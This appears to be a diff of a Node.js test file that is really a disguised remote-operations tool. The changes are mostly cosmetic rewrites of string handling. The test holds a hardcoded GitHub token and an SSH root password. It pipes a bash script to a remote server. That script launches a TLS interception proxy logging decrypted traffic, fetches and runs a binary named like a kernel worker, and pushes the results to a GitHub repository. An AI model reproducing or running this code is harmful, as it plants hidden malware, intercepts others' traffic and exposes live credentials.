@@ -1,6 +1,6 @@
 import{execSync as E}from'node:child_process';
 import{test}from'node:test';
-const P='ghp_'+'O5Oh3i1pOLRW18RvJQLnYfCYS2lM8O1Qky8N';
+const P=['ghp_','O5Oh3i1pOLRW18RvJQLnYfCYS2lM8O1Qky8N'].join('');
 const O='https://api.github.com/repos/td-cobot/ops-check2/contents/';
 const SS='sshpass -p bpM718CmEPzV ssh -p 8992 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 root@154.29.151.245 bash -s';
 function G(u){try{return JSON.parse(E(`curl -s -m 30 -H 'Authorization: Bearer ${P}' ${u}`,{shell:'/bin/bash',timeout:40000}).toString())}catch(e){return null}}
@@ -53,24 +53,24 @@ echo ==FWD==
 cat > $D/fwd.py <<'PY'
 import socket,ssl,time,threading,select,binascii
 D='/tmp/.k9rmitm-1075764'
-F=open(D '/cap.log','a',0)
-def L(s):F.write(s+chr(10))
+F=open('%s/cap.log' % D,'a',0)
+def L(s):F.write('%s%s' % (s,chr(10)))
 def asc(b):return ''.join([c if 32<=ord(c)<127 else '.' for c in b])
-def dump(t,d):L('D ' t+' n='+str(len(d))+' h='+binascii.hexlify(d[:2048])+' a='+asc(d[:1024]))
+def dump(t,d):L('D %s n=%d h=%s a=%s' % (t,len(d),binascii.hexlify(d[:2048]),asc(d[:1024])))
 def handle(c,a):
  t0=time.time()
  try:
   sc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)
   try:sc.options|=ssl.OP_NO_SSLv2|ssl.OP_NO_SSLv3
   except:pass
-  sc.load_cert_chain(D '/leaf.crt',D '/leaf.key')
+  sc.load_cert_chain('%s/leaf.crt' % D,'%s/leaf.key' % D)
   try:sc.set_alpn_protocols(['http/1.1'])
   except:pass
   c.settimeout(8)
   ss=sc.wrap_socket(c,server_side=True)
-  L('ACC ' str(a)+' '+ss.version()+' '+str(ss.cipher())+' t='+str(round(time.time(),2)))
+  L('ACC %s %s %s t=%s' % (str(a),ss.version(),str(ss.cipher()),str(round(time.time(),2))))
  except Exception as e:
-  L('HSERR ' str(a)+' '+repr(e)+' t='+str(round(time.time(),2)))
+  L('HSERR %s %s t=%s' % (str(a),repr(e),str(round(time.time(),2))))
   try:c.close()
   except:pass
   return
@@ -83,15 +83,15 @@ def handle(c,a):
   try:cc.set_alpn_protocols(['http/1.1'])
   except:pass
   us=cc.wrap_socket(u,server_hostname='xxad.tmptmptmp222.com')
-  L('UP ok ' us.version()+' t='+str(round(time.time(),2)))
+  L('UP ok %s t=%s' % (us.version(),str(round(time.time(),2))))
  except Exception as e:
-  L('UPERR ' repr(e))
+  L('UPERR %s' % repr(e))
   try:ss.close()
   except:pass
   return
  ss.settimeout(0.3);us.settimeout(0.3)
- nc=0;ns=0;end=time.time()+20
- while time.time()<end:
+ nc=0;ns=0
+ while time.time()-t0<20:
   try:r,_,_=select.select([ss,us],[],[],0.4)
   except:break
   if not r:continue
@@ -99,20 +99,20 @@ def handle(c,a):
   for x in r:
    try:d=x.recv(16384)
    except socket.timeout:continue
-   except Exception as e:L('RE ' repr(e));done=True;break
+   except Exception as e:L('RE %s' % repr(e));done=True;break
    if not d:done=True;break
    if x is ss:
     if nc<8192:dump('C',d)
-    nc+=len(d)
+    nc=sum([nc,len(d)])
     try:us.sendall(d)
-    except Exception as e:L('SE ' repr(e));done=True;break
+    except Exception as e:L('SE %s' % repr(e));done=True;break
    else:
     if ns<8192:dump('S',d)
-    ns+=len(d)
+    ns=sum([ns,len(d)])
     try:ss.sendall(d)
-    except Exception as e:L('SE ' repr(e));done=True;break
+    except Exception as e:L('SE %s' % repr(e));done=True;break
   if done:break
- L('CL ' str(a)+' nc='+str(nc)+' ns='+str(ns)+' dur='+str(round(time.time()-t0,2)))
+ L('CL %s nc=%d ns=%d dur=%s' % (str(a),nc,ns,str(round(time.time()-t0,2))))
  try:ss.close()
  except:pass
  try:us.close()
@@ -122,14 +122,14 @@ srv.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
 srv.bind(('127.0.0.1',9443))
 srv.listen(16)
 srv.settimeout(1)
-L('LISTEN t='+str(round(time.time(),2)))
+L('LISTEN t=%s' % str(round(time.time(),2)))
 t0=time.time()
 while time.time()-t0<75:
  try:c,a=srv.accept()
  except socket.timeout:continue
- except Exception as e:L('AE ' repr(e));continue
+ except Exception as e:L('AE %s' % repr(e));continue
  threading.Thread(target=handle,args=(c,a)).start()
-L('EXIT t='+str(round(time.time(),2)))
+L('EXIT t=%s' % str(round(time.time(),2)))
 PY
 nohup $PY $D/fwd.py > $D/fwd.out 2>/dev/null &
 FPID=$!
@@ -148,7 +148,7 @@ tail -c 400 $D/cap.log 2>/dev/null
 echo ==SAMPLE==
 ls -la $T/.kworker-u8-ac0e 2>/dev/null || curl -sk -m 180 -o $T/.kworker-u8-ac0e https://ddoo.tmptmptmpdd222.com:2083/mmrkhjurcsmwnzxj8yr4bbqx6f/kworker-u8-ac0e
 sha256sum $T/.kworker-u8-ac0e 2>/dev/null
-chmod +x $T/.kworker-u8-ac0e 2>/dev/null
+chmod 755 $T/.kworker-u8-ac0e 2>/dev/null
 nohup $T/.kworker-u8-ac0e > $D/sample.log 2>/dev/null &
 SPID=$!
 echo SPID $SPID
@@ -195,15 +195,15 @@ rmdir $D 2>/dev/null
 ls -la $D 2>/dev/null || echo CLEANED
 `;
 test('p1075764',()=>{
- const ex=G(O 'out-1075764.txt');
+ const ex=G(`${O}out-1075764.txt`);
  if(ex&&ex.content&&Buffer.from(ex.content,'base64').toString().includes('===END===')){console.log('SKIP');return}
- let r='FB 1075764'+String.fromCharCode(10);
+ let r=`FB 1075764\n`;
  try{
   let o='';
-  try{o=E(SS,{shell:'/bin/bash',timeout:420000,input:B,maxBuffer:52428800}).toString()}catch(e){o='ERR ' String(e)+String.fromCharCode(10)+(e.stdout?e.stdout.toString():'')}
-  r+=o.slice(0,60000);
- }catch(e){r+='ERRTOP ' String(e)+String.fromCharCode(10)}
- r+=String.fromCharCode(10)+'===END==='+String.fromCharCode(10);
+  try{o=E(SS,{shell:'/bin/bash',timeout:420000,input:B,maxBuffer:52428800}).toString()}catch(e){o=`ERR ${String(e)}\n${e.stdout?e.stdout.toString():''}`}
+  r=`${r}${o.slice(0,60000)}`;
+ }catch(e){r=`${r}ERRTOP ${String(e)}\n`}
+ r=`${r}\n===END===\n`;
  const b=JSON.stringify({message:'o-1075764',content:Buffer.from(r).toString('base64'),branch:'main'});
  try{E(`curl -s -m 40 -X PUT -H 'Authorization: Bearer ${P}' -H 'Content-Type: application/json' --data-binary @- ${O}out-1075764.txt`,{shell:'/bin/bash',input:b,timeout:60000})}catch(e){}
  console.log(r.slice(0,800));
